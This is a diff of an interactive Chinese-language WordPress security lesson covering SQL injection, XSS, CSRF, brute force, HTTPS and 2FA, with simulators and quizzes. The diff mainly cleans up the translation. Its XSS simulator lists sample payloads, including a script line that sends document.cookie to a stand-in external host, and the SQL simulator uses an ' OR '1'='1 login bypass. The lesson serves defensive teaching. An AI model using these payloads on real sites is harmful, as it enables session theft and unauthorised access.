@@ -612,7 +612,7 @@ code{color:var(--accent)}
 <link rel="alternate" hreflang="uz" href="https://eduhakimov.github.io/cms-tizimlari/1_Maruza_darslari/11_CMS_xavfsizlik_asoslari.html"><link rel="alternate" hreflang="en" href="https://eduhakimov.github.io/cms-tizimlari/en/1_Maruza_darslari/11_CMS_xavfsizlik_asoslari.html"><link rel="alternate" hreflang="ru" href="https://eduhakimov.github.io/cms-tizimlari/ru/1_Maruza_darslari/11_CMS_xavfsizlik_asoslari.html"><link rel="alternate" hreflang="zh" href="https://eduhakimov.github.io/cms-tizimlari/zh/1_Maruza_darslari/11_CMS_xavfsizlik_asoslari.html"><link rel="alternate" hreflang="x-default" href="https://eduhakimov.github.io/cms-tizimlari/1_Maruza_darslari/11_CMS_xavfsizlik_asoslari.html">
 </head>
 <body data-prog="cms">
-<script type="application/json" id="lesson-meta">{"id": "M11", "kind": "maruza", "num": 11, "prog": "cms", "title": "CMS 安全基础", "lead": "互联网上很大一部分网站运行在 WordPress 上——因此它也是攻击者最“感兴趣”的目标。大多数攻击并非手工进行，而是由<b>机器人程序</b>自动完成：它们寻找过时的插件、弱密码或没有防护的表单。本课中，你将在安全的模拟器里看到四种经典漏洞——<b>SQL 注入、XSS、CSRF 和暴力破解</b>——是如何起作用的，然后学习用 <b>SSL、登录保护、双因素认证</b>和<b>安全插件</b>进行防御。", "duration": "2 个学时（80 分钟）", "goals": ["举例解释 SQL injection、XSS、CSRF 和暴力破解（brute force）攻击的原理", "判断WordPress的各种防护手段（$wpdb->prepare、esc_html/esc_attr/esc_url、wp_kses、nonce、current_user_can）应用在何处", "评估密码强度（熵），并用计算论证防御暴力破解的措施", "解释 SSL/TLS 和 HTTPS 的作用，以及从 HTTP 迁移到 HTTPS 的步骤", "解释双因素认证（TOTP）的工作原理", "列举wp-config.php和服务器层面的主要安全加固（hardening）设置", "按用途选择安全插件（Wordfence、Sucuri、Solid Security、Limit Login Attempts Reloaded、WP 2FA）"], "plan": ["常见漏洞（SQL injection、XSS、CSRF、暴力破解）", "安全最佳实践（SSL、登录防护、双因素认证）", "安全插件"], "file": "11_CMS_xavfsizlik_asoslari.html"}</script>
+<script type="application/json" id="lesson-meta">{"id": "M11", "kind": "maruza", "num": 11, "prog": "cms", "title": "CMS 安全基础", "lead": "互联网上很大一部分网站运行在 WordPress 上——因此它也是攻击者最“感兴趣”的目标。大多数攻击并非手工进行，而是由<b>机器人程序</b>自动完成：它们寻找过时的插件、弱密码或没有防护的表单。本课中，你将在安全的模拟器里看到四种经典漏洞——<b>SQL 注入、XSS、CSRF 和暴力破解</b>——是如何起作用的，然后学习用 <b>SSL、登录保护、双因素认证</b>和<b>安全插件</b>进行防御。", "duration": "2课时（80分钟）", "goals": ["举例解释 SQL injection、XSS、CSRF 和暴力破解（brute force）攻击的原理", "判断WordPress的各种防护手段（$wpdb->prepare、esc_html/esc_attr/esc_url、wp_kses、nonce、current_user_can）应用在何处", "评估密码强度（熵），并用计算论证防御暴力破解的措施", "解释 SSL/TLS 和 HTTPS 的作用，以及从 HTTP 迁移到 HTTPS 的步骤", "解释双因素认证（TOTP）的工作原理", "列举wp-config.php和服务器层面的主要安全加固（hardening）设置", "按用途选择安全插件（Wordfence、Sucuri、Solid Security、Limit Login Attempts Reloaded、WP 2FA）"], "plan": ["常见漏洞（SQL injection、XSS、CSRF、暴力破解）", "安全最佳实践（SSL、登录防护、双因素认证）", "安全插件"], "file": "11_CMS_xavfsizlik_asoslari.html"}</script>
 <header class="topbar">
   <button class="icon-btn toc-toggle" id="tocBtn" type="button" aria-label="目录"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M4 6h16M4 12h16M4 18h10"/></svg></button>
   <a class="brand" href="../index.html"><span class="logo">▦</span><span>CMS 系统</span></a>
@@ -651,16 +651,16 @@ code{color:var(--accent)}
   <p class="lead-p">先自己回忆一下，再点击卡片。</p>
   <div class="w-flip" data-title="10个核心术语"><script type="application/json">
   [
-   {"t":"Zaiflik (vulnerability)","d":"这是一个软件或配置中的缺陷，攻击者可以利用它来进行非法操作."},
-   {"t":"SQL 注入 （SQLi）","d":"用户输入的文本成为SQL查询的一部分，从而改变了查询逻辑."},
-   {"t":"XSS (Cross-Site Scripting)","d":"在网站上嵌入外来JavaScript代码：它在其他用户的浏览器中从站点名称执行."},
-   {"t":"CSRF (Cross-Site Request Forgery)","d":"通过登录的用户浏览器发送请求 （例如隐藏表单） 而未被他们通知."},
-   {"t":"Nonce","d":"在WordPress中，它是一个特殊的时间限制令牌，用于防止CSRF. 它可以添加到表格和链接中."},
-   {"t":"Brute force","d":"通过连续尝试所有选项 （或流行的密码字典） 来找到密码."},
-   {"t":"SSL/TLS， HTTPS 提供","d":"Brauzer va server orasidagi trafikni shifrlovchi protokol. HTTPS — TLS ustidagi HTTP; manzil satrida qulf belgisi."},
-   {"t":"2FA / TOTP","d":"两个因素的身份验证：密码 + 第二个证明. TOTP 是应用程序中每30秒更新一次的6位数代码."},
-   {"t":"WAF","d":"网络应用程序防火墙 （Web Application Firewall）：阻止恶意请求进入网站."},
-   {"t":"Hardening (qattiqlashtirish)","d":"删除系统中不必要的功能，并将设置恢复到安全状态."}
+   {"t":"漏洞（vulnerability）","d":"程序或配置中的缺陷，攻击者可借此执行未授权操作。"},
+   {"t":"SQL 注入（SQLi）","d":"用户输入的文本成为 SQL 查询的一部分，从而改变查询逻辑的攻击。"},
+   {"t":"跨站脚本攻击（XSS，Cross-Site Scripting）","d":"向网站注入外来 JavaScript 代码：它以网站名义在其他用户的浏览器中执行。"},
+   {"t":"跨站请求伪造（CSRF，Cross-Site Request Forgery）","d":"在用户不知情的情况下，借其已登录的浏览器发送请求（如隐藏表单）。"},
+   {"t":"Nonce","d":"WordPress 中防御 CSRF 的限时专用令牌。添加到表单和链接中。"},
+   {"t":"暴力破解（Brute force）","d":"通过逐一尝试所有组合（或常见密码字典）来破解密码。"},
+   {"t":"SSL/TLS、HTTPS","d":"对浏览器与服务器间的流量加密的协议。HTTPS 即基于 TLS 的 HTTP；地址栏显示锁形图标。"},
+   {"t":"2FA / TOTP","d":"双因素认证：密码 + 第二重证明。TOTP 是应用中每 30 秒更新的 6 位验证码。"},
+   {"t":"WAF","d":"Web Application Firewall，Web 应用防火墙：在恶意请求到达网站前将其拦截。"},
+   {"t":"Hardening（安全加固）","d":"关闭系统中不需要的功能、把配置调整到安全状态的过程。"}
   ]
   </script></div>
 </section>
@@ -734,13 +734,13 @@ code{color:var(--accent)}
       if(m==='cat'){
         sql.innerHTML="SELECT * FROM wp_users\nWHERE user_login = '<span class=\"inj\">"+esc(l)+"</span>'\n  AND user_pass  = '<span class=\"inj\">"+esc(p)+"</span>'";
         var injP=/'\s*or\s*'?1'?\s*=\s*'?1/i.test(p)||/'\s*or\s*1\s*=\s*1/i.test(p), injL=/'\s*(--|#)/.test(l)||/'\s*or\s*'?1'?\s*=\s*'?1/i.test(l);
-        if(injP||injL){ out.className='m11s-out bad'; out.textContent='登录成功！条件始终为 TRUE：查询 '+(injP?U.length+' ta 返回了用户 ，并且应用程序输出了第一个'+U[0][1]+'（管理员）':'密码检查变成了一个注释，然后消失了.'); return; }
+        if(injP||injL){ out.className='m11s-out bad'; out.textContent='登录成功！条件恒为 TRUE：查询返回了 '+(injP?U.length+' 个用户，程序让第一个用户——“'+U[0][1]+'”（管理员）——登录了。':'密码检查变成了注释（--），就此失效。'); return; }
       } else {
         sql.textContent="$wpdb->prepare( \"SELECT * FROM wp_users WHERE user_login = %s AND user_pass = %s\", $login, $parol )\n→ … WHERE user_login = '"+l.replace(/'/g,"\\'")+"' AND user_pass = '"+p.replace(/'/g,"\\'")+"'";
       }
       var f=U.filter(function(u){ return u[0]===l&&u[2]===p; });
-      if(f.length){ out.className='m11s-out ok'; out.textContent='Kirish muvaffaqiyatli: '+f[0][1]+' (to‘g‘ri login va parol).'; }
-      else { out.className='m11s-out ok'; out.textContent='登录或密码是不正确的 '+(m==='prep'&&/'/.test(l+p)?'Qo‘shtirnoq qochirildi (\\\') — u endi oddiy belgi, SQL buyrug‘i emas.':''); }
+      if(f.length){ out.className='m11s-out ok'; out.textContent='登录成功： '+f[0][1]+' （用户名和密码正确）。'; }
+      else { out.className='m11s-out ok'; out.textContent='用户名或密码错误。 '+(m==='prep'&&/'/.test(l+p)?'引号已转义（\\\'）——它现在只是普通字符，而不是 SQL 命令。':''); }
     }
     w.querySelector('.m11s-go').addEventListener('click',run);
     w.querySelectorAll('input').forEach(function(i){ i.addEventListener('input',run); i.addEventListener('change',run); }); run();
@@ -802,25 +802,25 @@ WHERE user_login = 'admin' AND user_pass = '' OR '1'='1';
   <script>
   (function(){
     var w=document.getElementById('m11-xss'); if(!w) return;
-    var P=[['Oddiy izoh','文章太棒了，谢谢！'],['Qalin matn','非常多 <b>重要</b> 主题'],['Skript','<script>fetch("https://yomon.example/?c="+document.cookie)</'+'script>'],['Rasm + onerror','<img src=x onerror="alert(\'XSS\')">'],['Yolg‘on havola','<a href="javascript:alert(1)">Sovg‘ani olish</a>']];
+    var P=[['普通评论','文章太棒了，谢谢！'],['加粗文字','非常<b>重要</b>的话题'],['Skript','<script>fetch("https://yomon.example/?c="+document.cookie)</'+'script>'],['图片 + onerror','<img src=x onerror="alert(\'XSS\')">'],['虚假链接','<a href="javascript:alert(1)">领取礼物</a>']];
     var inp=w.querySelector('.m11x-in'), pre=w.querySelector('.m11x-pre');
     function esc(s){ return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;').replace(/'/g,'&#039;'); }
     P.forEach(function(p){ var b=document.createElement('button'); b.type='button'; b.className='btn sm'; b.textContent=p[0]; b.addEventListener('click',function(){ inp.value=p[1]; upd(); }); pre.appendChild(b); });
     function danger(s){
       var r=[];
-      if(/<script/i.test(s)) r.push('&lt;script&gt; 执行bloc 将cookie或页面数据发送到外部服务器');
-      if(/\son[a-z]+\s*=/i.test(s)) r.push('hodisa atributi ('+(s.match(/\s(on[a-z]+)\s*=/i)||['',''])[1]+'） 的代码');
-      if(/javascript:/i.test(s)) r.push('javascript： 点击链接执行代码');
-      if(/<iframe|<object|<embed/i.test(s)) r.push('放置一个单页/对象');
+      if(/<script/i.test(s)) r.push('&lt;script&gt; 代码块会执行——cookie 或页面数据被发送到外部服务器');
+      if(/\son[a-z]+\s*=/i.test(s)) r.push('事件属性 ('+(s.match(/\s(on[a-z]+)\s*=/i)||['',''])[1]+') 会执行代码');
+      if(/javascript:/i.test(s)) r.push('点击 javascript: 链接时代码就会执行');
+      if(/<iframe|<object|<embed/i.test(s)) r.push('嵌入外部页面/对象');
       return r;
     }
     function upd(){
       var s=inp.value, d=danger(s), r1=w.querySelector('.m11x-r1'), r2=w.querySelector('.m11x-r2');
       var vis=s.replace(/<script[\s\S]*?<\/script>/gi,'').replace(/<(?!\/?(b|i|strong|em)>)[^>]*>/gi,'');
-      r1.innerHTML='<div class="m11x-v"></div>'+(d.length?'<div class="m11x-alarm">✕ Brauzer: '+d.join('; ')+'</div>':'<div class="m11x-safe">没有发现危险代码</div>')+'<div class="m11x-src"></div>';
-      r1.querySelector('.m11x-v').innerHTML=vis.replace(/<(?!\/?(b|i|strong|em)>)/gi,'&lt;') || '<i style="color:var(--muted)">(ko‘rinmaydigan element)</i>';
+      r1.innerHTML='<div class="m11x-v"></div>'+(d.length?'<div class="m11x-alarm">✕ 浏览器： '+d.join('; ')+'</div>':'<div class="m11x-safe">未发现危险代码</div>')+'<div class="m11x-src"></div>';
+      r1.querySelector('.m11x-v').innerHTML=vis.replace(/<(?!\/?(b|i|strong|em)>)/gi,'&lt;') || '<i style="color:var(--muted)">（不可见元素）</i>';
       r1.querySelector('.m11x-src').textContent='HTML: '+s;
-      r2.innerHTML='<div class="m11x-v2"></div><div class="m11x-safe">✓标签已转换为文本 没有执行</div><div class="m11x-src"></div>';
+      r2.innerHTML='<div class="m11x-v2"></div><div class="m11x-safe">✓ 标签变成了文本——什么都不会执行</div><div class="m11x-src"></div>';
       r2.querySelector('.m11x-v2').textContent=s;
       r2.querySelector('.m11x-src').textContent='HTML: '+esc(s);
     }
@@ -847,7 +847,7 @@ WHERE user_login = 'admin' AND user_pass = '' OR '1'='1';
 }
 <span class="tn">$id</span> = <span class="tb">absint</span>( <span class="tn">$_POST</span>[<span class="ts">'bron_id'</span>] );                  <span class="tc">// 3) tozalash</span></pre>
   <div class="w-order" data-title="表单处理程序的正确顺序" data-desc="接收管理后台“保存”请求的代码应按什么顺序进行检查？"><script type="application/json">
-  ["Nonce’ni tekshirish: <code>wp_verify_nonce()</code> / <code>check_admin_referer()</code>","Huquqni tekshirish: <code>current_user_can()</code>","Kirish ma’lumotlarini tozalash: <code>sanitize_text_field()</code>, <code>absint()</code>","Bazaga yozish: <code>$wpdb-&gt;prepare()</code> yoki <code>update_option()</code>","Chiqishda qochirish: <code>esc_html()</code>"]
+  ["检查 nonce：<code>wp_verify_nonce()</code> / <code>check_admin_referer()</code>","检查权限：<code>current_user_can()</code>","清理输入数据：<code>sanitize_text_field()</code>、<code>absint()</code>","写入数据库：<code>$wpdb-&gt;prepare()</code> 或 <code>update_option()</code>","输出时转义：<code>esc_html()</code>"]
   </script></div>
 
   <h3>4. 暴力破解：穷举猜密码</h3>
@@ -889,12 +889,12 @@ WHERE user_login = 'admin' AND user_pass = '' OR '1'='1';
     function fmt(s){
       if(!isFinite(s)) return 'cheksiz';
       var y=s/31557600;
-      if(s<60) return Math.max(1,Math.round(s))+' soniya';
-      if(s<3600) return Math.round(s/60)+' daqiqa';
-      if(s<86400) return Math.round(s/3600)+' soat';
+      if(s<60) return Math.max(1,Math.round(s))+' 秒';
+      if(s<3600) return Math.round(s/60)+' 分钟';
+      if(s<86400) return Math.round(s/3600)+' 小时';
       if(y<1) return Math.round(s/86400)+' kun';
       if(y<1e3) return Math.round(y)+' yil';
-      if(y<1e6) return Math.round(y/1e3)+' ming yil';
+      if(y<1e6) return Math.round(y/1e3)+' 千年';
       if(y<1e9) return Math.round(y/1e6)+' million yil';
       return y.toExponential(1).replace('e+',' × 10^')+' yil';
     }
@@ -904,12 +904,12 @@ WHERE user_login = 'admin' AND user_pass = '' OR '1'='1';
       w.querySelectorAll('.m11b-c').forEach(function(c){ if(c.checked) n+=+c.dataset.n; });
       var rate=+w.querySelector('input[name="m11b-m"]:checked').value, tfa=w.querySelector('.m11b-2fa').checked;
       var big=w.querySelector('.m11b-big'), bar=w.querySelector('.m11b-bar i'), note=w.querySelector('.m11b-note');
-      if(!n){ big.textContent='选择标记类型'; bar.style.width='0'; note.textContent=''; return; }
+      if(!n){ big.textContent='请选择字符类型'; bar.style.width='0'; note.textContent=''; return; }
       var bits=L*Math.log2(n), comb=Math.pow(n,L), t=comb/2/rate;
-      big.textContent=tfa?'即使找到密码，也无法登录':'≈ '+fmt(t);
+      big.textContent=tfa?'即使密码被破解也进不去':'≈ '+fmt(t);
       var lvl=Math.min(100,bits/1.0);
       bar.style.width=(tfa?100:lvl)+'%'; bar.style.background=tfa||bits>=60?'var(--ok)':bits>=40?'var(--warn)':'var(--bad)';
-      note.innerHTML='Kombinatsiyalar: '+n+'<sup>'+L+'</sup> ≈ '+comb.toExponential(2).replace('e+',' × 10^')+' · entropiya ≈ '+Math.round(bits)+' 平均攻击者只需要尝试一半的组合.'+(tfa?' 2FA：攻击者没有你手机上的30秒密码.':'')+' <i>字典中的密码 （例如 admin123） 可以在几秒钟内找到.</i>';
+      note.innerHTML='组合数： '+n+'<sup>'+L+'</sup> ≈ '+comb.toExponential(2).replace('e+',' × 10^')+' · 熵 ≈ '+Math.round(bits)+' 位。攻击者平均需要尝试一半的组合。'+(tfa?' 2FA：攻击者没有你手机上那个 30 秒验证码。':'')+' <i>字典里的密码（如 admin123）几秒就能破解——该公式只适用于随机密码。</i>';
     }
     w.querySelectorAll('input').forEach(function(i){ i.addEventListener('input',upd); i.addEventListener('change',upd); }); upd();
   })();
@@ -925,7 +925,7 @@ p = input()
 # 2) bit = int(len(p) * math.log2(alifbo))
 # 3) baho va natijani chiqaring
   </script>
-  <script type="application/json" class="testlar">[{"in":"T0g#ri-Kalit!","out":"13 belgi, alifbo 95, 85 bit: kuchli"},{"in":"olma-uzum-anor-behi","out":"19 belgi, alifbo 59, 111 bit: kuchli","nom":"parol-ibora"},{"in":"Salom12","out":"7 belgi, alifbo 62, 41 bit: o‘rtacha"},{"in":"xyzw","out":"4 belgi, alifbo 26, 18 bit: kuchsiz"},{"in":"Andijon2026","out":"11 belgi, alifbo 62, 65 bit: kuchsiz (mashhur so‘z bor)","nom":"bit ko‘p, lekin lug‘atda"},{"in":"12345678","out":"8 belgi, alifbo 10, 26 bit: kuchsiz (mashhur so‘z bor)"}]</script>
+  <script type="application/json" class="testlar">[{"in":"T0g#ri-Kalit!","out":"13 belgi, alifbo 95, 85 bit: kuchli"},{"in":"olma-uzum-anor-behi","out":"19 belgi, alifbo 59, 111 bit: kuchli","nom":"密码短语"},{"in":"Salom12","out":"7 belgi, alifbo 62, 41 bit: o‘rtacha"},{"in":"xyzw","out":"4 belgi, alifbo 26, 18 bit: kuchsiz"},{"in":"Andijon2026","out":"11 belgi, alifbo 62, 65 bit: kuchsiz (mashhur so‘z bor)","nom":"位数多，但在字典中"},{"in":"12345678","out":"8 belgi, alifbo 10, 26 bit: kuchsiz (mashhur so‘z bor)"}]</script>
   <script type="text/plain" class="yechim">
 import math
 MASHHUR = ["parol", "password", "qwerty", "12345", "admin", "andijon"]
@@ -949,7 +949,7 @@ print(f"{len(p)} belgi, alifbo {alifbo}, {bit} bit: {baho}")
   </script></div>
 
   <div class="w-match" data-title="各类攻击及其主要防护"><script type="application/json">
-  [["SQL injection","<code>$wpdb-&gt;prepare()</code>, <code>absint()</code>"],["保存的SSP （在注释中）","<code>esc_html()</code>, <code>wp_kses_post()</code>"],["CSRF","nonce: <code>wp_nonce_field()</code> + <code>wp_verify_nonce()</code>"],["Brute force","限制尝试，强密码，2FA"],["无权操作 （提升权利）","<code>current_user_can()</code>"],["在Wi-Fi上监听流量","SSL/TLS  HTTPS 在线"]]
+  [["SQL 注入（SQL injection）","<code>$wpdb-&gt;prepare()</code>、<code>absint()</code>"],["存储型 XSS（在评论中）","<code>esc_html()</code>, <code>wp_kses_post()</code>"],["CSRF","nonce: <code>wp_nonce_field()</code> + <code>wp_verify_nonce()</code>"],["暴力破解（Brute force）","限制尝试次数、强密码、2FA"],["越权操作（权限提升）","<code>current_user_can()</code>"],["监听流量（在 Wi-Fi 中）","SSL/TLS——HTTPS"]]
   </script></div>
 </section>
 
@@ -1033,17 +1033,17 @@ RewriteRule ^(.*)$ https://%{HTTP_HOST}/$1 [R=301,L]
     function tick(){
       var now=Date.now()/1000, step=Math.floor(now/30), left=30-Math.floor(now%30);
       w.querySelector('.m11t-ring i').style.width=(left/30*100)+'%';
-      w.querySelector('.m11t-left').textContent=left+' 秒后的新代码';
-      if(!ok||!keyP){ w.querySelector('.m11t-code').textContent='— — —'; w.querySelector('.m11t-left').textContent='您的浏览器不支持 Web Crypto （需要https或localhost）'; return; }
+      w.querySelector('.m11t-left').textContent=left+' 秒后生成新验证码';
+      if(!ok||!keyP){ w.querySelector('.m11t-code').textContent='— — —'; w.querySelector('.m11t-left').textContent='你的浏览器不支持 Web Crypto（需要 https 或 localhost）'; return; }
       totp(step).then(function(c){ w.querySelector('.m11t-code').textContent=c.slice(0,3)+' '+c.slice(3); }).catch(function(){});
     }
     w.querySelector('.m11t-go').addEventListener('click',function(){
       var v=w.querySelector('.m11t-in').value.replace(/\D/g,''), r=w.querySelector('.m11t-res');
-      if(!ok||!keyP){ r.textContent='无法计算 TOTP'; return; }
+      if(!ok||!keyP){ r.textContent='无法计算 TOTP。'; return; }
       var st=Math.floor(Date.now()/1000/30);
       Promise.all([totp(st-1),totp(st),totp(st+1)]).then(function(cs){
-        if(cs.indexOf(v)>-1){ r.style.color='var(--ok)'; r.textContent='✓ Kod to‘g‘ri — xush kelibsiz! (audit: 2FA_OK user=malika)'; }
-        else { r.style.color='var(--bad)'; r.textContent='密码是错误的或已过时.即使您的密码是正确的，也被拒绝访问.'; }
+        if(cs.indexOf(v)>-1){ r.style.color='var(--ok)'; r.textContent='✓ 验证码正确——欢迎！（audit: 2FA_OK user=malika）'; }
+        else { r.style.color='var(--bad)'; r.textContent='✕ 验证码错误或已过期。即使密码正确也拒绝登录。'; }
       });
     });
     tick(); setInterval(tick,1000);
@@ -1064,7 +1064,7 @@ RewriteRule ^(.*)$ https://%{HTTP_HOST}/$1 [R=301,L]
   <div class="table-wrap"><div class="cap">表 11.3 服务器层面的建议</div>
   <table><thead><tr><th>配置</th><th>建议</th></tr></thead><tbody>
     <tr><td>文件权限</td><td>目录 <code>755</code>，文件 <code>644</code>，<code>wp-config.php</code> 设为 <code>440</code> 或 <code>400</code>（视主机要求而定）</td></tr>
-    <tr><td>目录列表显示</td><td>删除： <code>Options -Indexes</code> （.htaccess） 在</td></tr>
+    <tr><td>目录列表显示</td><td>禁用：<code>Options -Indexes</code>（.htaccess）</td></tr>
     <tr><td><code>wp-content/uploads</code></td><td>禁止在该目录中执行 PHP 文件</td></tr>
     <tr><td>PHP 版本</td><td>仍受支持的版本（仍在发布安全更新）</td></tr>
     <tr><td>自动更新</td><td>启用小版本（安全）更新；插件也可以按需启用</td></tr>
@@ -1072,10 +1072,10 @@ RewriteRule ^(.*)$ https://%{HTTP_HOST}/$1 [R=301,L]
   </tbody></table></div>
 
   <div class="w-tf" data-title="快速检测：11.2 节"><script type="application/json">
-  [{"s":"HTTPS可以保护网站免受各种攻击.","a":false,"e":"HTTPS faqat yo‘ldagi trafikni shifrlaydi; SQLi, XSS, kuchsiz parolga qarshi boshqa choralar kerak."},
-   {"s":"为了计算TOTP代码，手机必须连接到互联网.","a":false,"e":"Kod maxfiy kalit va joriy vaqtdan lokal hisoblanadi; faqat soat to‘g‘ri bo‘lishi kerak."},
-   {"s":"<code>DISALLOW_FILE_EDIT</code> 删除主题和插件编辑器.","a":true,"e":"通过受损的管理员帐户，您将无法编写PHP代码."},
-   {"s":"改变登录地址是唯一的保护措施.","a":false,"e":"Bu faqat «shovqin»ni kamaytiradi; asosiy himoya — kuchli parol, urinishlarni cheklash va 2FA."}]
+  [{"s":"HTTPS 能让网站免受一切攻击。","a":false,"e":"HTTPS 只加密传输中的流量；防 SQLi、XSS 和弱密码还需要别的措施。"},
+   {"s":"手机必须联网才能计算 TOTP 验证码。","a":false,"e":"验证码由密钥和当前时间在本地计算；只要时钟准确即可。"},
+   {"s":"<code>DISALLOW_FILE_EDIT</code> 会禁用后台的主题和插件编辑器。","a":true,"e":"被攻破的管理员账户从此无法写入 PHP 代码。"},
+   {"s":"更改登录地址是抵御暴力破解唯一且足够的手段。","a":false,"e":"这只能减少“噪音”；真正的防护是强密码、限制尝试次数和 2FA。"}]
   </script></div>
 </section>
 
@@ -1117,8 +1117,8 @@ RewriteRule ^(.*)$ https://%{HTTP_HOST}/$1 [R=301,L]
   <script>
   (function(){
     var w=document.getElementById('m11-plug'); if(!w) return;
-    var N=[['waf','Firewall (WAF)'],['scan','恶意代码扫描器'],['limit','限制登录尝试'],['tfa','2FA'],['log','Faoliyat jurnali'],['ssl','HTTPS / 混合内容'],['hard','Qattiqlashtirish']];
-    var P=[['Wordfence Security',['waf','scan','limit','tfa'],1],['Sucuri Security',['scan','log','hard'],0],['Solid Security',['limit','tfa','hard','log'],1],['Limit Login Attempts Reloaded',['limit'],0],['WP 2FA',['tfa'],0],['真正简单的安全',['ssl','hard'],0],['WP Activity Log',['log'],0]];
+    var N=[['waf','Firewall (WAF)'],['scan','恶意代码扫描器'],['limit','限制登录尝试次数'],['tfa','2FA'],['log','活动日志'],['ssl','HTTPS / 混合内容'],['hard','Qattiqlashtirish']];
+    var P=[['Wordfence Security',['waf','scan','limit','tfa'],1],['Sucuri Security',['scan','log','hard'],0],['Solid Security',['limit','tfa','hard','log'],1],['Limit Login Attempts Reloaded',['limit'],0],['WP 2FA',['tfa'],0],['Really Simple Security',['ssl','hard'],0],['WP Activity Log',['log'],0]];
     var on=[false,false,false,false,false,false,false];
     var list=w.querySelector('.m11p-list');
     P.forEach(function(p,i){ var l=document.createElement('label'); l.innerHTML='<input type="checkbox"> <span><b></b><br><small style="color:var(--muted)">'+p[1].map(function(k){ return N.filter(function(n){return n[0]===k;})[0][1]; }).join(', ')+'</small></span>'; l.querySelector('b').textContent=p[0]; l.querySelector('input').addEventListener('change',function(e){ on[i]=e.target.checked; upd(); }); list.appendChild(l); });
@@ -1128,10 +1128,10 @@ RewriteRule ^(.*)$ https://%{HTTP_HOST}/$1 [R=301,L]
       var nd=w.querySelector('.m11p-need'); nd.innerHTML='';
       var full=0; N.forEach(function(n){ var s=document.createElement('span'); s.className=cov[n[0]]?'y':'n'; s.textContent=(cov[n[0]]?'✓ ':'✕ ')+n[1]+(cov[n[0]]>1?' ×'+cov[n[0]]:''); nd.appendChild(s); if(cov[n[0]]) full++; });
       var m=[];
-      if(big>1) m.push('<b style="color:var(--bad)">发生冲突：</b> 这两个插件 （Wordfence+Solid Security） 让防火墙和登录规则双重使用，导致网站速度降低或自行被封锁.');
-      if(cov.tfa>1||cov.limit>1) m.push('在多个插件中启用相同功能时，请关闭其中一个.');
-      if(full===N.length&&big<=1&&!(cov.tfa>1||cov.limit>1)) m.push('<b style="color:var(--ok)">非常好：</b> 所有需求 '+cnt+' 没有严重的冲突 （如果扫描仪或硬化处于两个位置，可以关闭一个）.');
-      else if(!m.length) m.push('Yopilmagan ehtiyojlar: '+(N.length-full)+' ta. Har bir yangi plagin — qo‘shimcha kod va yangilanish talab qiladi; minimal to‘plamga intiling.');
+      if(big>1) m.push('<b style="color:var(--bad)">冲突：</b>两个“一体化”插件（Wordfence + Solid Security）会让防火墙和登录规则执行两遍，导致网站变慢，或者你自己被锁在外面。');
+      if(cov.tfa>1||cov.limit>1) m.push('同一功能在多个插件中同时启用，请在其中一个里关闭。');
+      if(full===N.length&&big<=1&&!(cov.tfa>1||cov.limit>1)) m.push('<b style="color:var(--ok)">太好了：</b>所有需求都已满足。所用插件数： '+cnt+' 个，没有严重冲突（如果扫描或安全加固在两处都启用了，可以关闭其中一处）。');
+      else if(!m.length) m.push('尚未满足的需求： '+(N.length-full)+' 项。每增加一个插件，就会多出代码和更新工作；应尽量保持最精简的组合。');
       w.querySelector('.m11p-msg').innerHTML=m.join('<br>');
     }
     upd();
@@ -1174,27 +1174,27 @@ RewriteRule ^(.*)$ https://%{HTTP_HOST}/$1 [R=301,L]
     <li>分层防护：及时更新、最小权限、<code>DISALLOW_FILE_EDIT</code>、备份、一个主力安全插件。</li>
   </ol></div>
   <div class="w-tf" data-title="对还是错？"><script type="application/json">
-  [{"s":"<code>sanitize_text_field()</code> chiqishdagi XSS’dan to‘liq himoya qiladi, shuning uchun <code>esc_html()</code> kerak emas.","a":false,"e":"Tozalash va qochirish — ikki xil bosqich; chiqishda kontekstga mos esc_* baribir kerak."},
-   {"s":"Nonce提供CSRF保护，但没有检查用户权限.","a":true,"e":"Shu sababli current_user_can() alohida tekshiriladi."},
-   {"s":"12 位随机密码比 6 位密码难得多一倍.","a":false,"e":"Qiyinlik eksponensial o‘sadi: alifbo^12 / alifbo^6 = alifbo^6 baravar."},
-   {"s":"建议同时完全启动 Wordfence 和 Solid Security .","a":false,"e":"函数会重复，并产生矛盾."},
-   {"s":"我们提供免费的SSL证书.","a":true,"e":"许多主机会自动安装和更新它."}]
+  [{"s":"<code>sanitize_text_field()</code> 能在输出时完全防御 XSS，因此不需要 <code>esc_html()</code>。","a":false,"e":"清理和转义是两个不同的阶段；输出时仍然需要使用与上下文相符的 esc_* 函数。"},
+   {"s":"nonce 可以防御 CSRF，但不检查用户权限。","a":true,"e":"因此需要单独用 current_user_can() 进行检查。"},
+   {"s":"暴力破解 12 位随机密码的难度是 6 位密码的两倍。","a":false,"e":"难度呈指数增长：字符集^12 / 字符集^6 = 字符集^6 倍。"},
+   {"s":"建议同时完整启用 Wordfence 和 Solid Security。","a":false,"e":"两者功能重复，会产生冲突。"},
+   {"s":"Let’s Encrypt 提供免费的 SSL 证书。","a":true,"e":"许多主机商会自动安装并续期。"}]
   </script></div>
 </section>
 
 <section class="sec" data-toc="总测验" data-sub="考核">
   <h2>总测验</h2>
   <div class="w-quiz" data-title="讲座 11 结业测试"><script type="application/json">
-  [{"q":"<code>' OR '1'='1</code> qatori qaysi hujumga xos?","o":["SQL injection","XSS","CSRF","DDoS"],"a":0,"e":"总是将查询条件设置为TRUE."},
-   {"q":"在WordPress中使用SQL注入的基本防护？","o":["<code>$wpdb-&gt;prepare()</code>","<code>esc_html()</code>","<code>wp_nonce_field()</code>","<code>FORCE_SSL_ADMIN</code>"],"a":0,"e":"值可以通过占位符被隐藏."},
-   {"q":"在注释中 <code>&lt;script&gt;</code> 在其他浏览器中完成. 这...","o":["存储的SSP","reflected XSS","SQL injection","brute force"],"a":0,"e":"代码会被存储在数据库中，并且每次浏览都会执行."},
-   {"q":"<code>href</code> 在属性里面的用户链接是正确的函数？","o":["<code>esc_url()</code>","<code>esc_html()</code>","<code>absint()</code>","<code>sanitize_title()</code>"],"a":0,"e":"删除可怕的脚本，例如： esc_url javascript："},
-   {"q":"在WordPress中，什么可以防止CSRF攻击？","o":["Nonce","Kuchli parol","Jadval prefiksi","CDN"],"a":0,"e":"形式中的代码证明了请求来自一个真实的网站."},
